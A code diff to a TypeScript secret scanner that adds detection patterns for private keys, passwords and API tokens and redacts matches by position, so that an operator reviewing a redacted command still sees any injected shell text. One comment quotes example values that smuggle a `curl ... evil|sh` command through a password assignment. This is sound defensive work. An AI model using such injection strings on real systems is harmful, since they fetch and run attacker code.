@@ -17,24 +17,135 @@ interface ScanFinding {
   preview: string;
 }
 
+interface ClaimedRange {
+  start: number;
+  end: number;
+  name: string;
+}
+
 interface ScanResult {
   findings: ScanFinding[];
   redacted: string;
   clean: boolean;
 }
 
+// Redacted text is what an operator reads before approving a command, so the
+// builders below only swallow what can be part of the secret. A value ends at
+// whitespace, a quote, a comma, a brace, a backslash, a shell operator, an
+// expansion or a percent escape: running on to the next space would let
+// `X_PASSWORD=aaaaaa;curl${IFS}evil|sh` or `X_PASSWORD=aaaaaa$IFS/bin/evil`
+// hide a command behind a redaction mark. When in doubt a rule leaves the tail
+// of an unusual password visible. Every repetition is bounded or cannot match
+// the same text in two ways, which keeps matching linear on hostile input.
+const raw = String.raw;
+
+/**
+ * The whole key block, not only its BEGIN line: that line is the one part that
+ * is not secret. Accepts real, escaped and missing newlines, JSON line arrays,
+ * indents, line numbers, diff, comment and quote prefixes, legacy headers, and
+ * a block without its END line. Body lines have to look like base64 data and
+ * not like an absolute path, so a command between the markers stays visible. A
+ * short last line can stay visible too: it is of no use without the rest.
+ */
+function privateKeyPattern(): RegExp {
+  const label = '(?:[A-Z0-9]{1,16} ){0,3}PRIVATE KEY(?: BLOCK)?-----';
+  const newline = raw`(?:\\{1,4}[rn]|[\r\n])`;
+  const lineNumber = raw`(?:[\w./-]{1,80}:)?[0-9]{1,5}(?:\\{1,4}t|[\t:| \u2192])[ \t]{0,4}`;
+  const prefix = raw`(?:${lineNumber})?(?:[-+#>|*]{1,2}[ \t]{0,4}|//[ \t]{1,4})?["'\x60]?`;
+  const arrayGap = raw`\\{0,7}["'],[ \t]{0,4}\\{0,7}["']`;
+  const gap = raw`(?:(?:[ \t"'\x60,+]{0,72}${newline})+[ \t]{0,64}${prefix}|[ \t]{1,4}|${arrayGap})`;
+  const data = '[A-Za-z0-9+/]';
+  const roots = 'app|bin|data|dev|etc|home|lib|media|mnt|opt|private|proc|root|run|sbin|srv|tmp|usr|var|workspace|Users';
+  const notAPath = `(?!\\+?/+(?:(?:${roots})/|[A-Za-z][a-z]*/[A-Z]?[a-z]+/))`;
+  const letters = `${notAPath}(?=${data}{0,120}[A-Z])(?=${data}{0,120}[a-z])`;
+  const mixed = `${letters}(?=${data}{0,120}[0-9])`;
+  const line = `(?:${mixed}${data}{40,}|${letters}${data}{60,})={0,2}`;
+  const lastLine = `(?:${mixed}${data}{24,}|${notAPath}${data}{0,74}={1,2})`;
+  const header = raw`(?:Proc-Type|DEK-Info|Version|Comment|Hash|Charset): (?:[\w \t.,:/()+@-]|<[\w.+-]{1,64}@[\w.-]{1,64}>){0,120}(?=${newline})`;
+  // The blank line after the headers can carry a prefix of its own.
+  const headers = raw`(?:(?:${gap}${header}){1,6}(?:${newline}[ \t]{0,64}${prefix})?)?`;
+  const body = `(?:${line})?(?:${headers}${gap}${line})*`;
+  const end = `(?:(?:${gap}${lastLine})?(?:${gap}=${data}{4})?(?:${gap})?-----END ${label})?`;
+  return new RegExp(`-----BEGIN ${label}${body}${end}`, 'g');
+}
+
+// No newline, and no space on one side only: `password= cmd` runs cmd.
+const SEPARATOR = raw`(?:=|[ \t]{1,8}=[ \t]{1,8}|[ \t]{0,8}:[ \t]{0,8})`;
+const VALUE_CHAR = raw`(?:[^\s'"\x60;|&<>(){},$%\\]|\$(?![\w({@*#?!$-])|%(?![0-9A-Fa-f]{2}))`;
+// Inside double quotes a single quote is part of the value.
+const QUOTED_VALUE_CHAR = VALUE_CHAR.replace("'", '');
+const NOT_A_MASK = raw`(?!\[REDACTED|%\w+%|x{3}|\*{3}|\.{3}|your[_-]|change[_-]?me|https?:)`;
+// What stands unquoted after "password:" in code and settings.
+const NOT_CODE = raw`(?!(?:string|number|boolean|undefined|required|optional|enabled|disabled|password|Uint8Array)(?!${VALUE_CHAR})`
+  + raw`|[\w.]+(?:\(|\[["'\d\]])|[\w.]+\.(?:password|passwd|pwd)(?!${VALUE_CHAR})`
+  + raw`|(?:process|import|os|env|config|cfg|settings|secrets|vars|self|this|req|request|ctx|context|props|state|data|body|params|args|opts|options|user|credentials|creds|input|form|values)\??\.[A-Za-z_])`;
+const NOT_A_PATH = raw`(?!(?:~|\.{1,2}|[A-Za-z]:)?[\\/])`;
+const NOT_IN_URL_QUERY = '(?<![?#]|(?<!&)&)';
+
+/** `DB_PASSWORD=value`: upper case with no spaces is an environment assignment. */
+function envPasswordPattern(): RegExp {
+  const service = 'DB|DATABASE|MYSQL|POSTGRES|PG|REDIS|MONGO|RABBITMQ|SMTP|MAIL|EMAIL|FTP|SSH|ADMIN|USER|ROOT|LOGIN|AUTH';
+  const key = `(?:PASSWORD=|PASSWD=|(?<=${service})_PASS=|PWD=${NOT_A_PATH})`;
+  return new RegExp(`${NOT_IN_URL_QUERY}${key}${NOT_A_MASK}${NOT_CODE}${VALUE_CHAR}{6,}`, 'g');
+}
+
+/**
+ * `password: value`, `password=value` and `--password value` in any case.
+ * Prose and code use these spellings too ("password: string",
+ * "connect(password=db_password)"), so the value has to mix letters and digits.
+ */
+function plainPasswordPattern(): RegExp {
+  const key = raw`(?:(?:password|passwd|pwd)${SEPARATOR}|--(?:password|passwd)[ \t]{1,8}(?!-))`;
+  const mixed = `(?=${VALUE_CHAR}{0,128}[0-9])(?=${VALUE_CHAR}{0,128}[A-Za-z])`;
+  return new RegExp(`${NOT_IN_URL_QUERY}${key}${NOT_A_PATH}${NOT_A_MASK}${NOT_CODE}${mixed}${VALUE_CHAR}{8,}`, 'gi');
+}
+
+/**
+ * `"key": "value"`, also when escaped inside other strings. Matches the value
+ * alone, so a JSON document stays valid JSON after redaction.
+ */
+function jsonValuePattern(key: string, value: string, singleQuotedValue = value): RegExp {
+  const before = (quote: string) => raw`(?<=(?:${key})(?:\\{0,7}['"])?${SEPARATOR}\\{0,7}${quote})`;
+  return new RegExp(`${before('"')}${value}|${before("'")}${singleQuotedValue}`, 'gi');
+}
+
+/**
+ * A label ("password": "Enter your password") or a selector ("#password") is
+ * not a secret: the value has to be one word with a digit or an inner symbol.
+ */
+function jsonPasswordPattern(): RegExp {
+  const value = (char: string) => raw`${NOT_A_MASK}(?=${char}{0,128}[0-9]|${char}{1,128}[!@^*+=~]${char})${char}{6,}(?!${char}|\s)`;
+  return jsonValuePattern('password|passwd|pwd', value(QUOTED_VALUE_CHAR), value(VALUE_CHAR));
+}
+
+// Where a token can start: not inside a word ("task-proj-..."), but right
+// after an escape ("\n", "\u003d", "%3D") or a terminal colour code.
+const TOKEN_START = raw`(?:(?<![A-Za-z0-9])|(?<=\\[nrt]|\\u[0-9A-Fa-f]{4}|\\x[0-9A-Fa-f]{2}|%[0-9A-Fa-f]{2}|\[[0-9;]{0,8}m))`;
+
 export const SECURITY_PATTERNS: SecurityPattern[] = [
+  // First, so that no other pattern claims a piece of the key body.
+  { name: 'private_key', pattern: privateKeyPattern(), category: 'private_key', severity: 'critical' },
   { name: 'api_key_generic', pattern: /(?:api[_-]?key|apikey)\s*[:=]\s*['"]?([A-Za-z0-9_\-]{16,})['"]?/gi, category: 'api_key', severity: 'critical' },
+  { name: 'api_key_generic', pattern: jsonValuePattern('api[_-]?key', '[A-Za-z0-9_-]{16,}'), category: 'api_key', severity: 'critical' },
   { name: 'aws_access_key', pattern: /AKIA[0-9A-Z]{16}/g, category: 'cloud_credential', severity: 'critical' },
   { name: 'aws_secret_key', pattern: /(?:aws)?[_-]?secret[_-]?(?:access)?[_-]?key\s*[:=]\s*['"]?([A-Za-z0-9/+=]{40})['"]?/gi, category: 'cloud_credential', severity: 'critical' },
+  { name: 'aws_secret_key', pattern: jsonValuePattern('secret[_-]?(?:access)?[_-]?key', '[A-Za-z0-9/+=]{40}(?![A-Za-z0-9/+=])'), category: 'cloud_credential', severity: 'critical' },
   { name: 'github_token', pattern: /gh[pousr]_[A-Za-z0-9_]{36,}/g, category: 'token', severity: 'critical' },
+  { name: 'github_token', pattern: /github_pat_[A-Za-z0-9_]{36,}/g, category: 'token', severity: 'critical' },
+  { name: 'npm_token', pattern: /npm_[A-Za-z0-9]{36,}/g, category: 'token', severity: 'critical' },
+  { name: 'dashclaw_key', pattern: /oc_live_[A-Za-z0-9_\-]{16,}/g, category: 'api_key', severity: 'critical' },
+  { name: 'google_api_key', pattern: new RegExp(raw`${TOKEN_START}AIza[A-Za-z0-9_\-]{35,}`, 'g'), category: 'api_key', severity: 'critical' },
   { name: 'openai_key', pattern: /sk-[A-Za-z0-9]{20,}/g, category: 'api_key', severity: 'critical' },
+  // Scoped keys carry "-" and "_" in the body.
+  { name: 'openai_key', pattern: new RegExp(raw`${TOKEN_START}sk-(?:proj|svcacct|admin)-[A-Za-z0-9_\-]{20,}`, 'g'), category: 'api_key', severity: 'critical' },
   { name: 'anthropic_key', pattern: /sk-ant-[A-Za-z0-9_\-]{20,}/g, category: 'api_key', severity: 'critical' },
   { name: 'stripe_key', pattern: /(?:sk|pk)_(?:live|test)_[A-Za-z0-9]{24,}/g, category: 'api_key', severity: 'critical' },
   { name: 'slack_token', pattern: /xox[bpsar]-[A-Za-z0-9\-]{10,}/g, category: 'token', severity: 'critical' },
   { name: 'jwt_token', pattern: /eyJ[A-Za-z0-9_-]{10,}\.eyJ[A-Za-z0-9_-]{10,}\.[A-Za-z0-9_-]{10,}/g, category: 'token', severity: 'high' },
-  { name: 'private_key', pattern: /-----BEGIN (?:RSA |EC |DSA |OPENSSH )?PRIVATE KEY-----/g, category: 'private_key', severity: 'critical' },
   { name: 'password_field', pattern: /(?:password|passwd|pwd)\s*[:=]\s*['"]([^'"]{6,})['"]?/gi, category: 'password', severity: 'high' },
+  { name: 'password_field', pattern: jsonPasswordPattern(), category: 'password', severity: 'high' },
+  { name: 'password_field', pattern: envPasswordPattern(), category: 'password', severity: 'high' },
+  { name: 'password_field', pattern: plainPasswordPattern(), category: 'password', severity: 'high' },
   { name: 'bearer_token', pattern: /Bearer\s+[A-Za-z0-9_\-\.]{20,}/g, category: 'token', severity: 'high' },
   { name: 'database_url', pattern: /(?:postgres|mysql|mongodb|redis):\/\/[^\s'"]{10,}/gi, category: 'connection_string', severity: 'critical' },
   // An explicit user:password allows URI sub-delimiters in the password
@@ -85,6 +196,37 @@ export function redactAny(value: unknown, findings: unknown[]): unknown {
 }
 
 /**
+ * Replaces each claimed range by position. Overlapping ranges merge into one
+ * mark that keeps the name of the pattern that claimed first. Working by
+ * position matters twice: replacing by text can hit an earlier copy that the
+ * pattern did not match and leave the real one in place, and a range that
+ * extends a claimed one would otherwise leave its remainder in clear text.
+ */
+function redactRanges(text: string, ranges: ClaimedRange[]): string {
+  const merged: Array<ClaimedRange & { rank: number }> = [];
+  const ordered = ranges.map((range, rank) => ({ ...range, rank })).sort((a, b) => a.start - b.start);
+  for (const range of ordered) {
+    const last = merged[merged.length - 1];
+    if (!last || range.start >= last.end) {
+      merged.push(range);
+      continue;
+    }
+    last.end = Math.max(last.end, range.end);
+    if (range.rank < last.rank) {
+      last.rank = range.rank;
+      last.name = range.name;
+    }
+  }
+  let out = '';
+  let cursor = 0;
+  for (const { start, end, name } of merged) {
+    out += `${text.slice(cursor, start)}[REDACTED:${name}]`;
+    cursor = end;
+  }
+  return out + text.slice(cursor);
+}
+
+/**
  * Scans text for sensitive data.
  */
 export function scanSensitiveData(text: unknown): ScanResult {
@@ -99,11 +241,9 @@ export function scanSensitiveData(text: unknown): ScanResult {
   // string, a strict subset) — that's a re-detection of text already
   // redacted, not a second finding. A match that merely overlaps but extends
   // beyond the claim (e.g. bearer_token wrapping an already-claimed
-  // jwt_token) is a distinct finding in its own right and is kept, even
-  // though the redaction it would perform is a no-op (the wrapped text is
-  // already gone from `redacted`).
-  const claimed: Array<[number, number]> = [];
-  let redacted = text;
+  // jwt_token) is a distinct finding in its own right and is kept; the two
+  // ranges are redacted as one.
+  const claimed: ClaimedRange[] = [];
 
   for (const { name, pattern, category, severity } of SECURITY_PATTERNS) {
     pattern.lastIndex = 0;
@@ -113,12 +253,11 @@ export function scanSensitiveData(text: unknown): ScanResult {
       if (full === undefined) break;
       const start = match.index;
       const end = start + full.length;
-      if (claimed.some(([s, e]) => start >= s && end <= e)) continue;
-      claimed.push([start, end]);
+      if (claimed.some((c) => start >= c.start && end <= c.end)) continue;
+      claimed.push({ start, end, name });
       findings.push({ pattern: name, category, severity, preview: full.substring(0, 8) + '***' });
-      redacted = redacted.replace(full, `[REDACTED:${name}]`);
     }
   }
 
-  return { findings, redacted, clean: findings.length === 0 };
+  return { findings, redacted: redactRanges(text, claimed), clean: findings.length === 0 };
 }
